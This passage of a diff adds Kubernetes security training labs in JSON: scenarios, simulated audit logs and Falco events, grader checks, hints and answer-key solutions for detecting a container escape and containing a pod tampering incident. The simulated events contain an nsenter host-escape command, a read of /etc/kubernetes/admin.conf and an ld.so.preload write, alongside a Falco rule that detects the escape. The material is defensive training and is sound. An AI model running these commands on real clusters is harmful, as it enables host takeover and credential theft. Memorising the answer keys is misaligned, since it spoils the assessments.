ets/registry\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.41\"],\"userAgent\":\"kubectl/v1.31.2\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"ci\",\"apiVersion\":\"v1\",\"name\":\"registry\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:45:00.120000Z\",\"stageTimestamp\":\"2026-01-14T02:45:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0024-3c1b-4d2e-8f90-1a2b3c4d0024\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:50:00.120000Z\",\"stageTimestamp\":\"2026-01-14T02:50:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0020-3c1b-4d2e-8f90-1a2b3c4d0020\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets/api-db\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:shop:api\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:shop\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.31\"],\"userAgent\":\"api/1.4\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\",\"name\":\"api-db\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T03:05:00.120000Z\",\"stageTimestamp\":\"2026-01-14T03:05:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0010-3c1b-4d2e-8f90-1a2b3c4d0010\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T03:20:00.120000Z\",\"stageTimestamp\":\"2026-01-14T03:20:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0011-3c1b-4d2e-8f90-1a2b3c4d0011\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T03:21:00.120000Z\",\"stageTimestamp\":\"2026-01-14T03:21:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0012-3c1b-4d2e-8f90-1a2b3c4d0012\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T03:22:00.120000Z\",\"stageTimestamp\":\"2026-01-14T03:22:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0013-3c1b-4d2e-8f90-1a2b3c4d0013\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T04:23:00.120000Z\",\"stageTimestamp\":\"2026-01-14T04:23:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0014-3c1b-4d2e-8f90-1a2b3c4d0014\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T04:24:00.120000Z\",\"stageTimestamp\":\"2026-01-14T04:24:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0015-3c1b-4d2e-8f90-1a2b3c4d0015\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T04:25:00.120000Z\",\"stageTimestamp\":\"2026-01-14T04:25:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0025-3c1b-4d2e-8f90-1a2b3c4d0025\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/ci/secrets/registry\",\"verb\":\"get\",\"user\":{\"username\":\"system:serviceaccount:ci:deployer\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:ci\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.41\"],\"userAgent\":\"kubectl/v1.31.2\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"ci\",\"apiVersion\":\"v1\",\"name\":\"registry\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T04:45:00.120000Z\",\"stageTimestamp\":\"2026-01-14T04:45:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0026-3c1b-4d2e-8f90-1a2b3c4d0026\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/pods\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T04:50:00.120000Z\",\"stageTimestamp\":\"2026-01-14T04:50:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0016-3c1b-4d2e-8f90-1a2b3c4d0016\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/shop/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"shop\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T05:26:00.120000Z\",\"stageTimestamp\":\"2026-01-14T05:26:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0017-3c1b-4d2e-8f90-1a2b3c4d0017\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/payments/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"payments\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T05:27:00.120000Z\",\"stageTimestamp\":\"2026-01-14T05:27:00.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0018-3c1b-4d2e-8f90-1a2b3c4d0018\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/kube-system/secrets\",\"verb\":\"list\",\"user\":{\"username\":\"system:serviceaccount:monitoring:exporter\",\"groups\":[\"system:serviceaccounts\",\"system:serviceaccounts:monitoring\",\"system:authenticated\"]},\"sourceIPs\":[\"10.244.0.88\"],\"userAgent\":\"exporter/0.9\",\"objectRef\":{\"resource\":\"secrets\",\"namespace\":\"kube-system\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T05:28:00.120000Z\",\"stageTimestamp\":\"2026-01-14T05:28:00.141000Z\"}\n",
+          "mode": "600"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The top reader is identified",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/top-reader.txt",
+            "matches": "^\\s*system:serviceaccount:monitoring:exporter\\s*$"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The exporter can no longer read Secrets",
+        "checks": [
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:monitoring:exporter",
+            "verb": "list",
+            "resource": "secrets",
+            "expect": false,
+            "namespace": "kube-system"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:monitoring:exporter",
+            "verb": "get",
+            "resource": "secrets",
+            "expect": false,
+            "namespace": "payments"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:monitoring:exporter",
+            "verb": "list",
+            "resource": "pods",
+            "expect": true,
+            "namespace": "shop"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:monitoring:exporter",
+            "verb": "watch",
+            "resource": "endpoints",
+            "expect": true,
+            "namespace": "shop"
+          },
+          {
+            "type": "rbacCan",
+            "as": "system:serviceaccount:monitoring:exporter",
+            "verb": "list",
+            "resource": "nodes",
+            "expect": true
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`jq -r 'select(.objectRef.resource == \"secrets\") | .user.username' audit.log | sort | uniq -c | sort -rn`",
+        "cost": 10
+      },
+      {
+        "text": "`kubectl edit clusterrole exporter` and delete `secrets` from the resource list.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "jq -r 'select(.objectRef.resource == \"secrets\" and (.verb == \"get\" or .verb == \"list\")) | .user.username' /var/log/kubernetes/audit/audit.log | sort | uniq -c | sort -rn",
+      "jq -r 'select(.objectRef.resource == \"secrets\" and (.verb == \"get\" or .verb == \"list\")) | .user.username' /var/log/kubernetes/audit/audit.log | sort | uniq -c | sort -rn | head -1 | awk '{print $2}' > /root/top-reader.txt",
+      "cat <<'EOF' > /root/exporter-role.yaml\napiVersion: rbac.authorization.k8s.io/v1\nkind: ClusterRole\nmetadata:\n  name: exporter\nrules:\n- apiGroups: [\"\"]\n  resources: [\"pods\", \"nodes\", \"services\", \"endpoints\"]\n  verbs: [\"get\", \"list\", \"watch\"]\nEOF",
+      "kubectl apply -f /root/exporter-role.yaml",
+      "kubectl auth can-i list secrets -n kube-system --as=system:serviceaccount:monitoring:exporter"
+    ],
+    "explanation": "Aggregation turns an audit log from a haystack into a ranking. `jq` extracts one field per event and `sort | uniq -c | sort -rn` counts them: per user, per resource, per source IP or per namespace. Unusual volume, new identities and access at odd hours are the patterns to look for.\n\nExporters and operators often ship with wide ClusterRoles \"to be safe\". `list secrets` cluster-wide returns every Secret's data, including other ServiceAccounts' tokens, so it is effectively cluster-admin for a determined attacker. Grant only what the component actually uses.",
+    "references": [
+      "https://kubernetes.io/docs/tasks/debug/debug-cluster/audit/",
+      "https://kubernetes.io/docs/concepts/security/rbac-good-practices/"
+    ]
+  },
+  {
+    "id": "lab-199",
+    "number": 199,
+    "title": "Detect and Block a Container Escape",
+    "domain": 6,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "falco",
+      "runtime-security",
+      "pod-security-admission",
+      "incident-response"
+    ],
+    "summary": "Detect nsenter-based escapes with Falco, remove the pod and make the namespace reject such pods.",
+    "scenario": "A privileged pod with `hostPID` can use `nsenter -t 1` to get a root shell on the node. Falco has recorded today's events.\n\n1. Create `/etc/falco/rules.d/escape.yaml` with rule `Container escape via nsenter` (priority `CRITICAL`) that fires when `nsenter` starts inside a container. Output starts with `Container escape attempt via nsenter` and includes `command=%proc.cmdline` and `k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name`. Load it.\n2. Write the pod that did it as `namespace/pod` to `/root/escape.txt` and delete the pod.\n3. Enforce the **baseline** Pod Security Standard on its namespace so privileged and `hostPID` pods are rejected. The `backup` pod must keep running.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ops\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: node-shell\n  namespace: ops\n  labels:\n    app: node-shell\nspec:\n  hostPID: true\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      privileged: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: backup\n  namespace: ops\n  labels:\n    app: backup\nspec:\n  containers:\n  - name: app\n    image: busybox:1.36\n    command: [\"sleep\", \"infinity\"]\n"
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "8efe48e0c12d",
+          "container.name": "app",
+          "container.image.repository": "busybox",
+          "container.image.tag": "1.36",
+          "k8s.ns.name": "ops",
+          "k8s.pod.name": "node-shell",
+          "evt.time": "13:20:01.118204771",
+          "evt.datetime": "2026-01-15T13:20:01.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "nsenter",
+          "proc.exepath": "/usr/bin/nsenter",
+          "proc.cmdline": "nsenter -t 1 -m -u -i -n -p -- bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "8efe48e0c12d",
+          "container.name": "app",
+          "container.image.repository": "busybox",
+          "container.image.tag": "1.36",
+          "k8s.ns.name": "ops",
+          "k8s.pod.name": "node-shell",
+          "evt.time": "13:20:09.774019231",
+          "evt.datetime": "2026-01-15T13:20:09.774019231Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c cat /etc/kubernetes/admin.conf",
+          "proc.pname": "bash",
+          "proc.tty": 0
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "fabe863cf536",
+          "container.name": "app",
+          "container.image.repository": "busybox",
+          "container.image.tag": "1.36",
+          "k8s.ns.name": "ops",
+          "k8s.pod.name": "backup",
+          "evt.time": "02:00:00.218004771",
+          "evt.datetime": "2026-01-15T02:00:00.218004771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "tar",
+          "proc.exepath": "/usr/bin/tar",
+          "proc.cmdline": "tar -czf /backup/etc.tgz /etc/passwd",
+          "proc.pname": "runc",
+          "proc.tty": 0
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The rule detects the escape",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "falco --validate /etc/falco/rules.d/escape.yaml >/dev/null 2>&1; echo $?",
+            "matches": "^0$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "journalctl -u falco --no-pager | grep -E \"Critical Container escape attempt via nsenter \\\\(command=nsenter -t 1\"",
+            "contains": "k8s_pod=node-shell"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The pod is gone",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "cat /root/escape.txt",
+            "matches": "^\\s*ops/node-shell\\s*$"
+          },
+          {
+            "type": "resourceExists",
+            "kind": "Pod",
+            "name": "node-shell",
+            "namespace": "ops",
+            "negate": true
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "backup",
+            "query": "status.phase",
+            "namespace": "ops",
+            "equals": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The namespace rejects host access",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Namespace",
+            "name": "ops",
+            "query": "metadata.labels['pod-security.kubernetes.io/enforce']",
+            "equals": "baseline"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t1 -n ops --image=busybox:1.36 --overrides='{\"spec\":{\"hostPID\":true,\"containers\":[{\"name\":\"t1\",\"image\":\"busybox:1.36\"}]}}'",
+            "contains": "violates PodSecurity"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl run t2 -n ops --image=busybox:1.36 --overrides='{\"spec\":{\"containers\":[{\"name\":\"t2\",\"image\":\"busybox:1.36\",\"securityContext\":{\"privileged\":true}}]}}'",
+            "contains": "violates PodSecurity"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`spawned_process and container and proc.name = nsenter`; restart Falco and read `journalctl -u falco`.",
+        "cost": 10
+      },
+      {
+        "text": "`kubectl label ns ops pod-security.kubernetes.io/enforce=baseline`. Baseline forbids privileged containers, host namespaces (`hostPID`, `hostNetwork`, `hostIPC`) and `hostPath` volumes.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/falco/rules.d/escape.yaml\n- rule: Container escape via nsenter\n  desc: nsenter was started inside a container, usually to enter the host's namespaces from a privileged pod.\n  condition: spawned_process and container and proc.name = nsenter\n  output: Container escape attempt via nsenter (command=%proc.cmdline user=%user.name container_id=%container.id image=%container.image.repository k8s_ns=%k8s.ns.name k8s_pod=%k8s.pod.name)\n  priority: CRITICAL\n  tags: [container, escape, mitre_privilege_escalation, T1611]\nEOF",
+      "falco --validate /etc/falco/rules.d/escape.yaml",
+      "systemctl restart falco",
+      "journalctl -u falco --no-pager | grep 'Container escape'",
+      "echo ops/node-shell > /root/escape.txt",
+      "kubectl delete pod node-shell -n ops",
+      "kubectl label ns ops pod-security.kubernetes.io/enforce=baseline"
+    ],
+    "explanation": "`privileged: true` plus `hostPID: true` is a container escape waiting to happen: `nsenter -t 1 -m -u -i -n -p` joins the namespaces of the host's init process and gives a root shell on the node, from which kubelet credentials and `/etc/kubernetes/admin.conf` are one `cat` away.\n\nDetection catches the act; Pod Security Admission removes the precondition. The baseline profile rejects privileged containers, host namespaces and hostPath volumes, which is why namespaces for ordinary workloads should never run below it.",
+    "references": [
+      "https://kubernetes.io/docs/concepts/security/pod-security-standards/#baseline",
+      "https://attack.mitre.org/techniques/T1611/"
+    ]
+  },
+  {
+    "id": "lab-200",
+    "number": 200,
+    "title": "Runtime Security Capstone: Detect, Attribute, Contain",
+    "domain": 6,
+    "difficulty": "expert",
+    "xp": 500,
+    "timeLimitMinutes": 40,
+    "tags": [
+      "falco",
+      "audit-analysis",
+      "incident-response",
+      "pod-security-admission",
+      "capstone"
+    ],
+    "summary": "Bring Falco back, use it and the audit log to reconstruct an intrusion, and close the gaps that allowed it.",
+    "scenario": "Overnight someone tampered with a workload in namespace `prod`, and Falco has not been running since a config change.\n\n1. Fix `/etc/falco/falco.yaml` so Falco starts. Keep its settings.\n2. From Falco's alerts, find the pod in which a file below `/etc` was written. Write it as `namespace/pod` to `/root/ir/pod.txt` and the file's path to `/root/ir/file.txt`.\n3. From the audit log (`/var/log/kubernetes/audit/audit.log`), find who **created** that pod and opened the shell in it. Write the username to `/root/ir/user.txt`.\n4. Contain: delete the pod, delete that user's RoleBinding in `prod`, and enforce the **baseline** Pod Security Standard on `prod`. The `web-5c9d7` pod and other users' access must stay.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: prod\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: pay-debug\n  namespace: prod\n  labels:\n    app: pay-debug\nspec:\n  containers:\n  - name: app\n    image: python:3.12-slim\n    command: [\"sleep\", \"infinity\"]\n    securityContext:\n      privileged: true\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web-5c9d7\n  namespace: prod\n  labels:\n    app: web\nspec:\n  containers:\n  - name: web\n    image: nginx:1.27\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: kai-admin\n  namespace: prod\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: ClusterRole\n  name: admin\nsubjects:\n- kind: User\n  apiGroup: rbac.authorization.k8s.io\n  name: kai\n",
+        "apiVersion: rbac.authorization.k8s.io/v1\nkind: RoleBinding\nmetadata:\n  name: zoe-edit\n  namespace: prod\nroleRef:\n  apiGroup: rbac.authorization.k8s.io\n  kind: ClusterRole\n  name: edit\nsubjects:\n- kind: User\n  apiGroup: rbac.authorization.k8s.io\n  name: zoe\n"
+      ],
+      "files": [
+        {
+          "path": "/etc/falco/falco.yaml",
+          "content": "# Falco main configuration (excerpt)\nrules_files:\n  - /etc/falco/falco_rules.yaml\n  - /etc/falco/falco_rules.local.yaml\n  - /etc/falco/rules.d\n\ntime_format_iso_8601: false\njson_output: false\nlog_stderr: true\nlog_syslog: true\nlog_level: info\npriority: debug\n\nfile_output:\n\tenabled: false\n\tkeep_alive: false\n\tfilename: /var/log/falco/events.log\n\nstdout_output:\n  enabled: true\n\nsyslog_output:\n  enabled: true\n"
+        },
+        {
+          "path": "/var/log/kubernetes/audit/audit.log",
+          "content": "{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0001-3c1b-4d2e-8f90-1a2b3c4d0001\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/prod/pods\",\"verb\":\"get\",\"user\":{\"username\":\"zoe\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.12\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"prod\",\"apiVersion\":\"v1\"},\"responseStatus\":{\"metadata\":{},\"code\":200},\"requestReceivedTimestamp\":\"2026-01-14T02:58:12.120000Z\",\"stageTimestamp\":\"2026-01-14T02:58:12.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Request\",\"auditID\":\"9e7a0002-3c1b-4d2e-8f90-1a2b3c4d0002\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/prod/pods\",\"verb\":\"create\",\"user\":{\"username\":\"kai\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.77\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"pay-debug\"},\"responseStatus\":{\"metadata\":{},\"code\":201},\"requestReceivedTimestamp\":\"2026-01-14T03:11:58.120000Z\",\"stageTimestamp\":\"2026-01-14T03:11:58.141000Z\",\"requestObject\":{\"kind\":\"Pod\",\"apiVersion\":\"v1\",\"metadata\":{\"name\":\"pay-debug\",\"namespace\":\"prod\"},\"spec\":{\"containers\":[{\"name\":\"app\",\"image\":\"python:3.12-slim\",\"command\":[\"sleep\",\"infinity\"],\"securityContext\":{\"privileged\":true}}]}}}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0003-3c1b-4d2e-8f90-1a2b3c4d0003\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/prod/pods/pay-debug/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"kai\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.77\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"pay-debug\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":101},\"requestReceivedTimestamp\":\"2026-01-14T03:12:39.120000Z\",\"stageTimestamp\":\"2026-01-14T03:12:39.141000Z\"}\n{\"kind\":\"Event\",\"apiVersion\":\"audit.k8s.io/v1\",\"level\":\"Metadata\",\"auditID\":\"9e7a0004-3c1b-4d2e-8f90-1a2b3c4d0004\",\"stage\":\"ResponseComplete\",\"requestURI\":\"/api/v1/namespaces/prod/pods/web-5c9d7/exec?command=sh&container=billing&stdin=true&stdout=true&tty=true\",\"verb\":\"create\",\"user\":{\"username\":\"zoe\",\"groups\":[\"system:authenticated\"]},\"sourceIPs\":[\"10.0.4.12\"],\"userAgent\":\"kubectl/v1.31.2 (linux/amd64) kubernetes/5864a46\",\"objectRef\":{\"resource\":\"pods\",\"namespace\":\"prod\",\"apiVersion\":\"v1\",\"name\":\"web-5c9d7\",\"subresource\":\"exec\"},\"responseStatus\":{\"metadata\":{},\"code\":101},\"requestReceivedTimestamp\":\"2026-01-14T03:30:00.120000Z\",\"stageTimestamp\":\"2026-01-14T03:30:00.141000Z\"}\n",
+          "mode": "600"
+        },
+        {
+          "path": "/root/ir/",
+          "content": ""
+        }
+      ],
+      "falcoEvents": [
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "f5bf7aa253f9",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "prod",
+          "k8s.pod.name": "pay-debug",
+          "evt.time": "03:12:40.118204771",
+          "evt.datetime": "2026-01-15T03:12:40.118204771Z",
+          "evt.type": "execve",
+          "evt.dir": "<",
+          "proc.name": "bash",
+          "proc.exepath": "/bin/bash",
+          "proc.cmdline": "bash",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "f5bf7aa253f9",
+          "container.name": "app",
+          "container.image.repository": "python",
+          "container.image.tag": "3.12-slim",
+          "k8s.ns.name": "prod",
+          "k8s.pod.name": "pay-debug",
+          "evt.time": "03:13:02.004211874",
+          "evt.datetime": "2026-01-15T03:13:02.004211874Z",
+          "evt.type": "openat",
+          "evt.dir": "<",
+          "evt.is_open_read": false,
+          "evt.is_open_write": true,
+          "fd.typechar": "f",
+          "fd.num": 3,
+          "fd.name": "/etc/ld.so.preload",
+          "proc.name": "sh",
+          "proc.exepath": "/bin/sh",
+          "proc.cmdline": "sh -c echo /tmp/.l/libhook.so > /etc/ld.so.preload",
+          "proc.pname": "runc",
+          "proc.tty": 34816
+        },
+        {
+          "user.name": "root",
+          "user.uid": 0,
+          "user.loginuid": -1,
+          "container.id": "eca702880836",
+          "container.name": "app",
